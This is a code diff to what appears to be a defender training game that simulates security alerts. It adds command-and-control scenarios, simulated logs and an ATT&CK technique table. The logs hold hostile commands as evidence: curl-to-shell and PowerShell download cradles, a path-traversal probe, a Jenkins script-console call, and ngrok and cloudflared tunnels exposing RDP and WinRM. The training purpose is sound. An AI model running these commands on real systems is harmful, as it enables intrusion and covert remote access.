@@ -213,6 +213,14 @@ html.coaching .sfoot{padding-bottom:calc(var(--coachh,150px) + 70px)}
 .ghost.danger{color:var(--rd);border-color:rgba(255,77,109,.45)}
 .why{margin-top:6px;font-size:13px;font-weight:600}.why.bad{color:var(--rd)}.why.mid{color:var(--am)}
 .menu.returning .hero h1{font-size:40px}.menu.returning .hero .sub{display:none}.menu.returning .hero{padding-bottom:6px}
+.atts{display:flex;flex-wrap:wrap;gap:6px;margin-top:6px}
+.att{display:inline-block;font:500 11.5px var(--mono);color:var(--cy);background:rgba(80,200,255,.07);border:1px solid rgba(80,200,255,.25);border-radius:7px;padding:4px 7px;text-decoration:none;line-height:1.35}
+.att i{font-style:normal;color:var(--mu);margin-right:2px}
+.tacs{padding:6px 14px}.tac{display:grid;grid-template-columns:1fr 92px 44px;gap:4px 10px;align-items:center;padding:9px 0;border-bottom:1px solid var(--bd)}
+.tac:last-child{border-bottom:0}.tac span{font-size:14px}.tac b{font:600 13px var(--mono);text-align:right}
+.tac small{grid-column:1/-1;font:500 11px var(--mono);color:var(--mu)}
+.bar{height:7px;background:var(--p2);border-radius:4px;overflow:hidden}.bar i{display:block;height:100%}
+.bar i.ok{background:var(--ac)}.bar i.mid{background:var(--am)}.bar i.bad{background:var(--rd)}
 .helpbtn{display:block;width:100%;margin:0 0 14px;padding:12px 14px;border:1px solid var(--bd);border-radius:12px;background:var(--p1);color:var(--cy);font:600 14px var(--sans);text-align:left}
 .help h2{margin:10px 0 6px}
 .faq-h{margin:22px 2px 8px;font:700 12px var(--mono);letter-spacing:.16em;color:var(--mu)}
@@ -348,6 +356,7 @@ const SCN = [
   'Domain controller: DC-01. Domain admins: adm.kowalski.'
  ],
  ents:{
+  'domain:officecdn-sync.com':['Domain · first seen today · uncategorized',0],
   'host:WS-ACCT-14':['Workstation · Accounting · primary user j.ramirez · 10.20.4.114',50],
   'host:FS-02':['File server · finance shares · 10.20.2.15',150],
   'host:DC-01':['Domain controller · 10.20.0.10',500],
@@ -453,6 +462,12 @@ const SCN = [
          [1.5,'Sysmon 11',R`host=WS-ACCT-14 image=powershell.exe file=C:\Users\j.ramirez\AppData\Roaming\Microsoft\odupd.exe`]],
      hint:'Office should never be the parent of a hidden PowerShell. Where is it connecting to?',
      explain:'Real attack (T1059.001). A macro launched a PowerShell download cradle that talks to the same IP as the phishing stage. Isolate WS-ACCT-14. The attacker is running as j.ramirez, so disable that account as well.'},
+    {id:'n1k1',t:56,stage:'Command and control (HTTPS beacon)',sev:'Medium',src:'Proxy',title:'Periodic outbound connections with a regular interval',
+     desc:'A workstation keeps calling the same external site on a near-fixed timer.',
+     req:['host:WS-ACCT-14'],adds:['domain:officecdn-sync.com'],
+     ev:[[0,'Proxy',R`src=WS-ACCT-14 user=j.ramirez process=powershell.exe dst=officecdn-sync.com (185.220.101.47) path=/api/v2/status method=POST interval=60s jitter=±18% count=17 bytes_out=310 bytes_in=96 category=uncategorized first_seen=today`,1]],
+     hint:'Which process, and does the timing look like a person?',
+     explain:'Real attack (T1071.001). The PowerShell stage from the macro checks in every 60 seconds with jitter so it looks less mechanical. Block officecdn-sync.com and isolate WS-ACCT-14: a blocked implant falls back to a backup domain.'},
     {id:'n1c3',t:74,stage:'Persistence',sev:'Medium',src:'SIEM',title:'Scheduled task runs a binary from a user AppData folder',
      desc:'A scheduled task was registered to run a binary from a user-writable profile path at every logon.',
      req:['host:WS-ACCT-14'],adds:[],
@@ -462,7 +477,7 @@ const SCN = [
      explain:'Real attack (T1053.005). odupd.exe was dropped by the PowerShell stage. The task is named to look like OneDrive, and it beacons every minute. The host needs isolating.'},
     {id:'n1c4',t:118,stage:'Credential access (Kerberoasting)',sev:'High',src:'Identity',title:'Possible Kerberoasting: burst of RC4 service tickets',
      desc:'One account requested service tickets for 9 SPNs in 40 seconds, all with RC4 encryption (0x17).',
-     req:['host:WS-ACCT-14','user:j.ramirez'],adds:['user:svc_sql'],
+     req:['host:WS-ACCT-14','user:j.ramirez','domain:officecdn-sync.com'],adds:['user:svc_sql'],
      ev:[[0,'Win 4769',R`host=DC-01 account=j.ramirez@HARBORLINE.LOCAL service=svc_sql spn=MSSQLSvc/SQL-01.harborline.local:1433 enc=0x17 client=10.20.4.114`,1],
          [0.2,'Win 4769',R`host=DC-01 account=j.ramirez@HARBORLINE.LOCAL service=svc_web spn=HTTP/intranet.harborline.local enc=0x17 client=10.20.4.114`,1],
          [0.4,'Win 4769',R`host=DC-01 account=j.ramirez@HARBORLINE.LOCAL service=svc_reporting enc=0x17 client=10.20.4.114 (+6 more SPNs)`]],
@@ -600,6 +615,12 @@ const SCN = [
          [0.6,'Sysmon 3',R`host=DEV-LT-22 image=nodehelper.exe dst=91.208.197.14:443 bytes_out=48KB`]],
      hint:'Assume everything that file held is now in the attacker\u2019s hands. What credentials can you revoke?',
      explain:'Real attack. The dropper stole k.osei\u2019s cloud key AKIAHBK0SEI7, his kubeconfig and his session cookies. Revoke the key and disable k.osei, not just the laptop. Stolen credentials work from anywhere.'},
+    {id:'n2k1',t:66,stage:'Command and control (chat API)',sev:'Medium',src:'EDR',title:'Process polling a cloud API on a schedule',
+     desc:'An unsigned process on a developer laptop is talking to a messaging API every few seconds.',
+     req:['host:DEV-LT-22'],adds:[],
+     ev:[[0,'EDR',R`host=DEV-LT-22 user=k.osei image=nodehelper.exe signed=false dst=api.telegram.org path=/bot7781…/getUpdates interval=5s count=520 bytes_out=varies (uploads after each poll)`,1]],
+     hint:'Is this a chat app, or something pretending to be one?',
+     explain:'Real attack (T1102.002). The implant takes orders through a Telegram bot. You can\u2019t block a whole messaging service for one implant, so isolate DEV-LT-22 and revoke what it stole.'},
     {id:'n2c3',t:92,stage:'Cloud reconnaissance',sev:'High',src:'Cloud',title:'Developer access key used from an unfamiliar hosting IP',
      desc:'A developer\u2019s key made API calls from a VPS with no history at Harborline.',
      req:['key:AKIAHBK0SEI7'],adds:[],
@@ -992,7 +1013,8 @@ const SCN = [
     {id:'n5c1',t:18,stage:'Initial access (edge exploit)',sev:'High',src:'Network',title:'Exploit pattern against the VPN appliance',
      desc:'A path-traversal request against the appliance API, followed by the web server spawning a shell.',
      req:[],adds:['host:VPN-EDGE-01','ip:5.181.159.33'],
-     ev:[[0,'EdgeGate',R`httpd POST /api/v1/totp/user-backup-code/../../license/keys-status;id src=5.181.159.33 status=200`,1],
+     ev:[[-12,'EdgeGate',R`httpd GET /api/v1/configuration/version src=5.181.159.33 ua="Mozilla/5.0 zgrab/0.x" status=200 (version check, 1 request)`],
+         [0,'EdgeGate',R`httpd POST /api/v1/totp/user-backup-code/../../license/keys-status;id src=5.181.159.33 status=200`,1],
          [0.4,'EdgeGate',R`process parent=httpd cmd="sh -c curl -s http://5.181.159.33/x | sh" host=VPN-EDGE-01`,1]],
      hint:'Read the advisory in the logs, then look at the path in that request.',
      explain:'Real attack. This is the exploit from tonight\u2019s advisory, landing on the unpatched appliance while everyone is busy with the outage. Isolating VPN-EDGE-01 cuts off remote access for the night, which hurts, and is the right call.'},
@@ -1003,9 +1025,15 @@ const SCN = [
          [0,'LDAP',R`host=DC-01 account=svc_ldapbind src=10.10.0.2 query="(objectClass=user)" attrs=* results=4,812`,1]],
      hint:'Compare it with the bind account\u2019s normal pattern.',
      explain:'Real attack. The attacker read the bind password out of the appliance config and dumped the whole directory. Disable svc_ldapbind.'},
+    {id:'n5k1',t:74,stage:'Command and control (tool transfer)',sev:'High',src:'Firewall',title:'Appliance making outbound connections',
+     desc:'The VPN appliance downloaded a file from the internet and started calling out.',
+     req:['host:VPN-EDGE-01'],adds:[],
+     ev:[[0,'Firewall',R`src=VPN-EDGE-01 dst=5.181.159.33:443 GET /u bytes_in=2.1MB then interval=120s sessions=9 (appliance outbound policy: vendor update host only)`,1]],
+     hint:'Where is the appliance allowed to talk to?',
+     explain:'Real attack (T1105, T1071.001). After the exploit, the appliance pulled down a backdoor and began beaconing back to the exploit IP. Block 5.181.159.33 and isolate VPN-EDGE-01.'},
     {id:'n5c3',t:96,stage:'Lateral movement',sev:'High',src:'SIEM',title:'Bind account logged on interactively to a file server',
      desc:'A service account that only does LDAP binds opened an RDP session.',
-     req:['host:VPN-EDGE-01','user:svc_ldapbind'],adds:['host:FS-PORT-01'],
+     req:['host:VPN-EDGE-01','user:svc_ldapbind','ip:5.181.159.33'],adds:['host:FS-PORT-01'],
      ev:[[0,'Win 4624',R`host=FS-PORT-01 type=10 (RDP) account=HARBORLINE\svc_ldapbind src=10.10.0.2`,1]],
      hint:'Does this account ever log on like this?',
      explain:'Real attack. svc_ldapbind should never RDP anywhere. The attacker used the appliance as a pivot into the port network.'},
@@ -1156,6 +1184,7 @@ const SCN = [
   'Tonight: CHG-2610 removes old templates. adm.kowalski uses smart card logon from his PAW for maintenance.'
  ],
  ents:{
+  'domain:hr-portal-sync.azureedge.net':['CDN-hosted domain · first seen today',0],
   'host:WS-HR-05':['Workstation · HR · k.bell · 10.20.10.5',50],
   'host:CA-01':['Enterprise certificate authority · 10.20.0.30',400],
   'host:DC-01':['Domain controller · 10.20.0.10',500],
@@ -1213,9 +1242,15 @@ const SCN = [
      ev:[[0,'LDAP',R`host=DC-01 src=10.20.10.5 account=k.bell query="(objectClass=pKICertificateTemplate)" attrs=msPKI-Certificate-Name-Flag,nTSecurityDescriptor`,1]],
      hint:'Why would HR care about certificate templates?',
      explain:'Real attack. Tools like Certify do exactly this to find a vulnerable template.'},
+    {id:'n7k1',t:84,stage:'Command and control (domain fronting)',sev:'Medium',src:'Proxy',title:'Periodic outbound connections with a regular interval',
+     desc:'rundll32 on an HR workstation is calling out on a timer through a CDN.',
+     req:['host:WS-HR-05'],adds:['domain:hr-portal-sync.azureedge.net'],
+     ev:[[0,'Proxy',R`src=WS-HR-05 user=k.bell process=rundll32.exe dst=ajax.cdn-edge.net sni=ajax.cdn-edge.net host=hr-portal-sync.azureedge.net interval=45s jitter=±25% count=30 (SNI and Host header differ)`,1]],
+     hint:'Why is rundll32 talking to anything, and why do SNI and Host differ?',
+     explain:'Real attack (T1071.001, T1090.004). The ISO implant hides its C2 behind a CDN: the TLS SNI says one site, the HTTP Host header asks for another. Block hr-portal-sync.azureedge.net and isolate WS-HR-05.'},
     {id:'n7c3',t:110,stage:'Privilege escalation (ESC1)',sev:'High',src:'PKI',title:'Certificate requested in another user\u2019s name',
      desc:'k.bell requested a certificate from HRUserAuth with adm.kowalski as the subject.',
-     req:['host:WS-HR-05','user:k.bell'],adds:['key:cert-7F3A'],
+     req:['host:WS-HR-05','user:k.bell','domain:hr-portal-sync.azureedge.net'],adds:['key:cert-7F3A'],
      ev:[[0,'Win 4887',R`host=CA-01 requester=HARBORLINE\k.bell template=HRUserAuth san=upn:adm.kowalski@harborline.local serial=cert-7F3A issued=yes`,1]],
      hint:'Compare it with the SCEP certificate. Requester versus subject.',
      explain:'Real attack (ESC1). The legacy template lets the requester name anyone. Revoke cert-7F3A at the CA. Disabling k.bell won\u2019t stop a certificate that authenticates as adm.kowalski.'},
@@ -1541,6 +1576,7 @@ const SCN = [
   'Containing the firewall itself would take the whole company offline. Find a smaller move.'
  ],
  ents:{
+  'domain:trycloudflare.com':['Cloudflare quick-tunnel service · not used by Harborline (NET-12 blocks tunnels)',0],
   'host:FW-01':['Perimeter firewall · HA primary · 10.10.0.1',800],
   'vendor:FW-WAN-MGMT':['Firewall management interface reachable from the internet (WAN) · disabling it is safe',0],
   'user:fw_support':['Local firewall admin · created tonight',0],
@@ -1589,7 +1625,8 @@ const SCN = [
     {id:'n11c1',t:16,stage:'Initial access (edge auth bypass)',sev:'High',src:'Firewall',title:'Firewall admin session from the internet without a login',
      desc:'An admin websocket session opened on the WAN interface with no successful authentication event.',
      req:[],adds:['vendor:FW-WAN-MGMT','ip:185.174.137.9'],
-     ev:[[0,'FW-01',R`mgmt websocket /ws/cli session=super_admin src=185.174.137.9 interface=wan (FW-WAN-MGMT) auth_event=none`,1]],
+     ev:[[-10,'FW-01',R`mgmt GET /remote/fgt_lang?lang=/../../../..//////////dev/ src=185.174.137.9 status=403 (fingerprinting)`],
+         [0,'FW-01',R`mgmt websocket /ws/cli session=super_admin src=185.174.137.9 interface=wan (FW-WAN-MGMT) auth_event=none`,1]],
      hint:'Read audit finding AUD-77.',
      explain:'Real attack. An auth bypass on the exposed management interface. Don\u2019t isolate the firewall: turn off WAN management (suspend FW-WAN-MGMT) and block the IP.'},
     {id:'n11c2',t:46,stage:'Persistence (rogue admin)',sev:'High',src:'Firewall',title:'New local admin account on the firewall',
@@ -1616,9 +1653,15 @@ const SCN = [
      ev:[[-2,'Win 4625',R`host=RDS-01 failures=2,300 users=310 src=185.174.137.9`,1],[0,'Win 4624',R`host=RDS-01 type=10 account=HARBORLINE\w.chang src=185.174.137.9`,1]],
      hint:'The door was open for 46 minutes.',
      explain:'Real attack. A weak password on an exposed RDP server. Isolate RDS-01 and disable w.chang.'},
+    {id:'n11k1',t:200,stage:'Command and control (tunnel)',sev:'High',src:'EDR',title:'Tunnel client connected out to the internet',
+     desc:'A renamed tunnel client on the RDS server is publishing RDP to the internet.',
+     req:['host:RDS-01'],adds:['domain:trycloudflare.com'],
+     ev:[[0,'EDR',R`host=RDS-01 user=w.chang image=C:\Users\Public\svchost.exe original_name=cloudflared.exe cmd="tunnel --url rdp://localhost:3389" tunnel_domain=trycloudflare.com dst=region1.v2.argotunnel.com:7844`,1]],
+     hint:'What is the binary really, and what is it exposing?',
+     explain:'Real attack (T1572). A Cloudflare quick tunnel renamed to svchost.exe gives the attacker RDP that never touches your firewall rule. Block trycloudflare.com and isolate RDS-01.'},
     {id:'n11c6',t:222,stage:'Privilege escalation',sev:'Critical',src:'EDR',title:'Deployment service account password found in a script on RDS-01',
      desc:'A batch file on the dispatch server contains svc_deploy\u2019s password, and it was just used.',
-     req:['host:RDS-01'],adds:['user:svc_deploy'],
+     req:['host:RDS-01','domain:trycloudflare.com'],adds:['user:svc_deploy'],
      ev:[[0,'Sysmon 1',R`host=RDS-01 user=w.chang image=findstr.exe cmd="findstr /si password C:\Scripts\*.bat"`,1],[1,'Win 4648',R`host=RDS-01 explicit_creds account=svc_deploy target=FS-02`,1]],
      hint:'Credentials in scripts.',
      explain:'Real attack. svc_deploy is local admin on every server. Disable it.'},
@@ -1737,6 +1780,7 @@ const SCN = [
   'Earlier tonight, adm.kowalski remoted into WS-WH-08 to help c.webb (REQ-9020).'
  ],
  ents:{
+  'domain:wh-sync.cloud':['Domain · registered 6 days ago',0],
   'host:WS-WH-08':['Workstation · warehouse office · c.webb · local admin rights (exception) · 10.20.16.8',50],
   'host:FS-02':['File server · finance shares · 10.20.2.15',150],
   'host:BKP-01':['Backup server · 10.20.1.30',150],
@@ -1796,9 +1840,15 @@ const SCN = [
      ev:[[0,'Sysmon 5',R`host=WS-WH-08 terminated=EDRSensor.exe,EDRUpdate.exe by=setup.exe via=rwdrv.sys`,1]],
      hint:'Compare it with the upgrade restart.',
      explain:'Real attack. Your main sensor on this box is gone. Isolate it at the network level.'},
+    {id:'n13k1',t:68,stage:'Command and control (DNS over HTTPS)',sev:'Medium',src:'Proxy',title:'High-entropy DNS subdomains from one host',
+     desc:'A warehouse workstation is resolving long random names through a public DoH resolver.',
+     req:['host:WS-WH-08'],adds:['domain:wh-sync.cloud'],
+     ev:[[0,'Proxy',R`src=WS-WH-08 process=setup.exe dst=dns.google path=/resolve type=TXT qname=<48-char base32>.wh-sync.cloud zone=wh-sync.cloud count=310 interval≈20s (TLS-inspected DoH)`,1]],
+     hint:'EDR is dead on that box. What can the network still see?',
+     explain:'Real attack (T1071.004, T1572). With EDR killed, the implant tunnels C2 through DNS-over-HTTPS to Google\u2019s resolver. The proxy still sees it. Block wh-sync.cloud and isolate WS-WH-08.'},
     {id:'n13c4',t:84,stage:'Credential theft',sev:'Critical',src:'Sysmon',title:'LSASS read on the blinded workstation',
      desc:'A cached domain admin session is in memory, left over from earlier remote assistance.',
-     req:['host:WS-WH-08'],adds:['user:adm.kowalski'],
+     req:['host:WS-WH-08','domain:wh-sync.cloud'],adds:['user:adm.kowalski'],
      ev:[[0,'Sysmon 10',R`host=WS-WH-08 source=setup.exe target=lsass.exe access=0x1FFFFF`,1]],
      hint:'Read REQ-9020 again.',
      explain:'Real attack. adm.kowalski\u2019s session from the 22:35 assist was never logged off. Disable him.'},
@@ -1872,7 +1922,8 @@ const SCN = [
     {id:'n14c1',t:15,stage:'Initial access (exposed service)',sev:'High',src:'Cloud',title:'Jenkins script console executed code from the internet',
      desc:'An anonymous request ran a Groovy script on JENKINS-OLD.',
      req:[],adds:['host:JENKINS-OLD','ip:193.142.146.35'],
-     ev:[[0,'Jenkins',R`POST /scriptText src=193.142.146.35 user=anonymous script="println 'id'.execute().text"`,1]],
+     ev:[[-11,'Jenkins',R`GET /login src=193.142.146.35 ua="nuclei" status=200 x-jenkins=2.150 (version disclosed)`],
+         [0,'Jenkins',R`POST /scriptText src=193.142.146.35 user=anonymous script="println 'id'.execute().text"`,1]],
      hint:'Read the asset note on JENKINS-OLD.',
      explain:'Real attack. An unauthenticated script console means remote code execution. Isolate JENKINS-OLD. Nobody owns it, so nobody will miss it.'},
     {id:'n14c2',t:42,stage:'Credential theft (metadata)',sev:'High',src:'Cloud',title:'Instance role credentials pulled from metadata (IMDSv1)',
@@ -2132,6 +2183,7 @@ const SCN = [
   'Tonight: l.fong checks out a privileged password from the PAM vault for patching (CHG-2810).'
  ],
  ents:{
+  'vendor:SyncDrive-app':['Microsoft 365 app registered in an outside tenant · not approved',0],
   'vendor:FleetLink':['FleetLink telematics agent · auto-update · installed on 60 hosts · suspending stops truck tracking',250],
   'domain:fleetlink-cdn-update.com':['Domain registered 4 weeks ago · not FleetLink\u2019s',0],
   'domain:cdn.fleetlink.com':['FleetLink\u2019s legitimate update CDN',200],
@@ -2185,9 +2237,15 @@ const SCN = [
      ev:[[0,'Sysmon 7',R`hosts=WS-IT-07,WS-FIN-02 image=FleetLinkAgent.exe loaded=C:\ProgramData\FleetLink\d3dcompiler_47.dll signed=no src=fleetlink-cdn-update.com`,1]],
      hint:'',
      explain:'Real attack. The attacker picked IT (vault access) and treasury (money). Isolate both.'},
+    {id:'n17k1',t:70,stage:'Command and control (cloud API)',sev:'Medium',src:'Proxy',title:'Process polling a cloud API on a schedule',
+     desc:'The FleetLink agent is reading a OneDrive folder that belongs to another tenant.',
+     req:['host:WS-IT-07'],adds:['vendor:SyncDrive-app'],
+     ev:[[0,'Proxy',R`src=WS-IT-07 process=FleetLinkAgent.exe dst=graph.microsoft.com path=/v1.0/drives/b!x9Q…/root:/sync/inbox method=GET interval=120s app=SyncDrive-app tenant=unknown (not Harborline)`,1]],
+     hint:'',
+     explain:'Real attack (T1102.002). The second stage uses Microsoft Graph and an attacker-owned OneDrive as its command channel, so it blends in with Office traffic. Tenant restrictions can cut off SyncDrive-app; isolate WS-IT-07 as well.'},
     {id:'n17c3',t:92,stage:'Credential theft',sev:'High',src:'EDR',title:'Browser session cookies stolen from the IT workstation',
      desc:'The DLL read r.hale\u2019s browser cookies, including the PAM web session.',
-     req:['host:WS-IT-07'],adds:['user:r.hale'],
+     req:['host:WS-IT-07','vendor:SyncDrive-app'],adds:['user:r.hale'],
      ev:[[0,'EDR',R`file_read host=WS-IT-07 image=FleetLinkAgent.exe file="Chrome\Default\Network\Cookies" (pam.harborline.local session)`,1]],
      hint:'',
      explain:'Real attack. The PAM session cookie is gone. Disable r.hale to kill his sessions.'},
@@ -2738,6 +2796,12 @@ const SCN = [
      req:['user:r.stroud','host:BL-VPN-01'],adds:['host:BL-DISPATCH-01'],
      ev:[[0,'Win 4624',R`host=BL-DISPATCH-01 type=10 account=BAYLINE\r.stroud src=10.50.0.2 (BL-VPN-01 pool)`,1]],
      hint:'Compare it with m.ives\u2019s session.',explain:'Real attack. Dispatchers don\u2019t RDP to servers.'},
+    {id:'n23k1',t:68,stage:'Command and control (remote-access tool)',sev:'Medium',src:'EDR',title:'Remote-access tool started a session',
+     desc:'A remote-access tool was silently installed on the dispatch server.',
+     req:['host:BL-DISPATCH-01'],adds:[],
+     ev:[[0,'EDR',R`host=BL-DISPATCH-01 user=r.stroud image=C:\ProgramData\AnyDesk\AnyDesk.exe cmd="--install --start-with-win --silent" relay=relay-ad07.anydesk-relay.net peer_id=1284551903 ticket=none`,1]],
+     hint:'Is there a ticket? Who installed it?',
+     explain:'Real attack (T1219). Ransomware crews install legitimate remote tools so their access survives a password reset. No ticket, installed from a VPN session. Isolate BL-DISPATCH-01.'},
     {id:'n23c3',t:92,stage:'Privilege escalation',sev:'High',src:'Sysmon',title:'Backup account password found in a script on the dispatch server',
      desc:'A batch file on BL-DISPATCH-01 contained svc_veeam_bl\u2019s password.',
      req:['host:BL-DISPATCH-01'],adds:['user:svc_veeam_bl'],
@@ -2817,9 +2881,15 @@ const SCN = [
      req:[],adds:['host:WS-BL-230','user:c.lindqvist','ip:185.81.68.93'],
      ev:[[0,'Sysmon 1',R`host=WS-BL-230 user=c.lindqvist parent=patcher.exe image=powershell.exe cmd="-nop -w hidden -enc …"`,1],[0.3,'Sysmon 3',R`host=WS-BL-230 image=powershell.exe dst=185.81.68.93:443`,1]],
      hint:'Where did patcher.exe come from?',explain:'Real attack. Isolate the laptop, disable the contractor account and block the IP.'},
+    {id:'n24k1',t:32,stage:'Command and control (non-standard port)',sev:'Medium',src:'Firewall',title:'TLS on a non-standard port',
+     desc:'A contractor workstation holds a TLS session to a VPS on port 8888.',
+     req:['host:WS-BL-230'],adds:[],
+     ev:[[0,'Firewall',R`src=WS-BL-230 dst=185.81.68.93:8888 proto=TLS cert=self-signed (CN=localhost) interval=30s jitter=±30% sessions=36`,1]],
+     hint:'Port, certificate and timing.',
+     explain:'Real attack (T1571, T1573.002). The trojanized patcher\u2019s implant beacons over TLS on a non-standard port with a self-signed certificate. Block 185.81.68.93 and isolate WS-BL-230.'},
     {id:'n24c2',t:50,stage:'Lateral movement',sev:'High',src:'Identity',title:'Contractor account logged on to the delegation server',
      desc:'c.lindqvist RDP\u2019d into BL-APP-05 from the infected laptop outside his support window.',
-     req:['host:WS-BL-230','user:c.lindqvist'],adds:['host:BL-APP-05'],
+     req:['host:WS-BL-230','user:c.lindqvist','ip:185.81.68.93'],adds:['host:BL-APP-05'],
      ev:[[0,'Win 4624',R`host=BL-APP-05 type=10 account=BAYLINE\c.lindqvist src=10.50.4.230`,1]],
      hint:'Read BL-AUD-7.',explain:'Real attack. The attacker is now on a server trusted to impersonate anyone who connects to it.'},
     {id:'n24c3',t:96,stage:'Coercion',sev:'High',src:'Identity',title:'Domain controller authenticated to the Bayline app server',
@@ -3049,7 +3119,8 @@ const SCN = [
     {id:'n27c1',t:16,stage:'Initial access (exposed kubelet)',sev:'Medium',src:'Kubernetes',title:'Anonymous request to the kubelet exec endpoint from the internet',
      desc:'An unauthenticated client called /exec on a worker node’s kubelet.',
      req:[],adds:['host:k8s-node-07','ip:91.191.209.18'],
-     ev:[[0,'kubelet',R`host=k8s-node-07 POST /exec/monitoring/metrics-exporter/exporter?command=sh user=system:anonymous src=91.191.209.18 status=101`,1]],
+     ev:[[-10,'kubelet',R`host=k8s-node-07 GET /pods src=91.191.209.18 user=system:anonymous status=200 (pod list returned)`],
+         [0,'kubelet',R`host=k8s-node-07 POST /exec/monitoring/metrics-exporter/exporter?command=sh user=system:anonymous src=91.191.209.18 status=101`,1]],
      hint:'Read CFG-88 and NET-512.',explain:'Real attack. Isolate (cordon and drain) k8s-node-07 and block the IP.'},
     {id:'n27c2',t:48,stage:'Execution',sev:'High',src:'Kubernetes',title:'Shell spawned in the privileged monitoring pod',
      desc:'An interactive shell in metrics-exporter downloaded a tool.',
@@ -3527,6 +3598,12 @@ const SCN = [
      req:['user:badge-4471'],adds:['host:ROGUE-PI','ip:5.188.86.172'],
      ev:[[0,'NAC',R`port=2B-04 mac=b8:27:eb:3a:11:9c host=ROGUE-PI ip=10.20.30.77 vlan=corp (NET-77 exception)`,1],[1,'Firewall',R`src=ROGUE-PI dst=5.188.86.172:443 proto=tls (reverse tunnel)`,1]],
      hint:'Who uses conference rooms at midnight?',explain:'Real attack. A drop box with a reverse tunnel. Isolate ROGUE-PI and block the IP.'},
+    {id:'n33k1',t:62,stage:'Command and control (reverse SSH)',sev:'Medium',src:'Firewall',title:'Tunnel client connected out to the internet',
+     desc:'An unknown device holds a long-lived SSH session out to the internet on port 443.',
+     req:['host:ROGUE-PI'],adds:[],
+     ev:[[0,'Firewall',R`src=ROGUE-PI (10.20.30.77) dst=5.188.86.172:443 proto=SSH (not TLS) session=persistent 38m bytes=small both ways`,1]],
+     hint:'What protocol is on port 443?',
+     explain:'Real attack (T1572). The drop box phones home with a reverse SSH tunnel on 443 so it looks like web traffic. Block 5.188.86.172 and pull ROGUE-PI off the network.'},
     {id:'n33c3',t:90,stage:'Discovery',sev:'Medium',src:'Network',title:'Rogue device scanning the corporate network',
      desc:'Port scans and LLMNR poisoning from 10.20.30.77.',
      req:['host:ROGUE-PI'],adds:[],
@@ -3534,7 +3611,7 @@ const SCN = [
      hint:'Responder means credentials are next.',explain:'Real attack. Capturing NTLM authentications.'},
     {id:'n33c4',t:140,stage:'NTLM relay',sev:'Critical',src:'PKI',title:'Certificate issued to the DC via relayed NTLM',
      desc:'A coerced DC authentication was relayed to CA-01 web enrollment.',
-     req:['host:ROGUE-PI'],adds:['user:svc_scanner'],
+     req:['host:ROGUE-PI','ip:5.188.86.172'],adds:['user:svc_scanner'],
      ev:[[0,'Win 4887',R`host=CA-01 requester=DC-01$ via=HTTP web enrollment src=10.20.30.77 (relayed NTLM) template=DomainController`,1],[0.5,'Win 4624',R`host=CA-01 account=svc_scanner src=10.20.30.77 auth=NTLM (captured hash used)`,1]],
      hint:'Read ESC8.',explain:'Real attack. The attacker now holds a certificate for the domain controller. Isolate the device now.'},
     {id:'n33c5',t:196,stage:'Domain compromise',sev:'Critical',src:'Identity',title:'DCSync with the forged DC certificate',fatal:true,
@@ -3558,6 +3635,7 @@ const SCN = [
   'Tonight: CoolAir pushes a scheduled firmware update to the rooftop units (CHG-3230), and facilities changes setpoints for the weekend.'
  ],
  ents:{
+  'domain:ngrok.io':['Tunnel service · not used by Harborline (NET-12 blocks tunnels)',0],
   'vendor:CoolAir':['CoolAir Services remote portal · HVAC/BMS vendor access',120],
   'user:coolair_svc':['Shared CoolAir technician account',60],
   'host:BMS-SRV-01':['Building management server · HVAC · corporate VLAN · 10.20.70.5',150],
@@ -3603,9 +3681,15 @@ const SCN = [
      req:['user:coolair_svc'],adds:['host:BMS-SRV-01'],
      ev:[[0,'Sysmon 1',R`host=BMS-SRV-01 parent=CoolAirAgent.exe image=powershell.exe cmd="Invoke-WebRequest http://109.205.213.30/t.ps1 | iex"`,1]],
      hint:'HVAC software doesn\u2019t need PowerShell download cradles.',explain:'Real attack. Isolate BMS-SRV-01.'},
+    {id:'n34k1',t:72,stage:'Command and control (tunnel)',sev:'Medium',src:'EDR',title:'Tunnel client connected out to the internet',
+     desc:'A tunnel client on the building management server is exposing remote management.',
+     req:['host:BMS-SRV-01'],adds:['domain:ngrok.io'],
+     ev:[[0,'EDR',R`host=BMS-SRV-01 parent=CoolAirAgent.exe image=C:\Windows\Temp\ngrok.exe cmd="ngrok tcp 5985" tunnel_domain=ngrok.io dst=tunnel.us.ngrok.com:443`,1]],
+     hint:'What is port 5985, and who launched ngrok?',
+     explain:'Real attack (T1572). ngrok publishes WinRM (5985) from the building server to the attacker. Block ngrok.io and isolate BMS-SRV-01.'},
     {id:'n34c3',t:96,stage:'Discovery (flat network)',sev:'High',src:'IDS',title:'Building server scanning the corporate network',
      desc:'BMS-SRV-01 is scanning IT subnets.',
-     req:['host:BMS-SRV-01'],adds:[],
+     req:['host:BMS-SRV-01','domain:ngrok.io'],adds:[],
      ev:[[0,'IDS',R`src=BMS-SRV-01 scan targets=10.20.0.0/16 ports=445,3389,1433 (NET-90 flat VLAN)`,1]],
      hint:'Read NET-90.',explain:'Real attack. Nothing stops it reaching IT.'},
     {id:'n34c4',t:146,stage:'Credential access',sev:'High',src:'Identity',title:'Backup account used from the building server',
@@ -4280,6 +4364,200 @@ function shiftBanner(){
   <button class="primary" data-act="resume">Resume shift</button>
   ${d.mode==='probation'?'<button class="ghost" data-act="saved-handoff">Hand off now (scores the shift)</button>':'<button class="ghost" data-act="saved-discard">Discard practice shift</button>'}</div>`;
 }
+/* ============================== MITRE ATT&CK ============================== */
+/* MITRE ATT&CK (Enterprise v16 + ICS) techniques used in Graveyard Shift. [name, tactic] */
+const ATTACK = {
+ 'T1595.002':['Active Scanning: Vulnerability Scanning','Reconnaissance'],
+ 'T1593':['Search Open Websites/Domains','Reconnaissance'],
+ 'T1589.002':['Gather Victim Identity Info: Email Addresses','Reconnaissance'],
+ 'T1583.001':['Acquire Infrastructure: Domains','Resource Development'],
+ 'T1566.001':['Phishing: Spearphishing Attachment','Initial Access'],
+ 'T1566.002':['Phishing: Spearphishing Link','Initial Access'],
+ 'T1566.004':['Phishing: Spearphishing Voice','Initial Access'],
+ 'T1190':['Exploit Public-Facing Application','Initial Access'],
+ 'T1133':['External Remote Services','Initial Access'],
+ 'T1078':['Valid Accounts','Initial Access'],
+ 'T1078.004':['Valid Accounts: Cloud Accounts','Initial Access'],
+ 'T1199':['Trusted Relationship','Initial Access'],
+ 'T1195.001':['Supply Chain Compromise: Software Dependencies','Initial Access'],
+ 'T1195.002':['Supply Chain Compromise: Software Supply Chain','Initial Access'],
+ 'T1189':['Drive-by Compromise','Initial Access'],
+ 'T1091':['Replication Through Removable Media','Initial Access'],
+ 'T1200':['Hardware Additions','Initial Access'],
